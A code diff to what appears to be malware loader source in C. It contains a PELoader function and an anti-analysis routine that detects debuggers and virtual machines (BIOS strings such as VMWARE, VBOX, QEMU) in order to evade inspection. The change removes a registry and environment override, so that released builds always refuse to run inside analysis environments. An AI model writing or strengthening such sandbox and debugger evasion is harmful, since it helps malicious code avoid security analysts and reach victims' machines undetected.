@@ -707,7 +707,8 @@ void PELoader(char* data, DWORD datasize) {
 // ================== ANTI-ANALYSIS & CLEANUP ==================
 // Each check is runtime-configurable: set the same-named environment
 // variable to 1 to skip it for one run (AA_SKIP_DEBUGGER, AA_SKIP_BIOS,
-// AA_SKIP_UPTIME, AA_SKIP_RAM). LZ_ALLOW_VM=1 still skips everything.
+// AA_SKIP_UPTIME, AA_SKIP_RAM). LZ_ALLOW_VM is compile-time only
+// (-DLZ_ALLOW_VM on lab builds); no env/registry knob ships.
 static const char* AA_BIOS_TOKENS[] = { "VMWARE", "VBOX", "QEMU", "XEN", "INNOTEK", NULL };
 
 static int aa_flag(const char* name) {
@@ -722,12 +723,9 @@ static int aa_flag(const char* name) {
 
 BOOL anti_analysis() {
     if (!aa_flag("AA_SKIP_DEBUGGER") && IsDebuggerPresent()) return TRUE;
-    char allowBuf[8] = {0};
-    DWORD allowSize = sizeof(allowBuf);
-    if (RegGetValueA(HKEY_CURRENT_USER, "Environment", "LZ_ALLOW_VM", RRF_RT_REG_SZ, NULL, allowBuf, &allowSize) == ERROR_SUCCESS
-        || GetEnvironmentVariableA("LZ_ALLOW_VM", allowBuf, sizeof(allowBuf)) > 0) {
-        if (allowBuf[0] == '1') return FALSE;
-    }
+#ifdef LZ_ALLOW_VM
+    return FALSE;
+#endif
     if (!aa_flag("AA_SKIP_BIOS")) {
         HKEY hKey;
         if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System", 0, KEY_READ, &hKey) == ERROR_SUCCESS) {
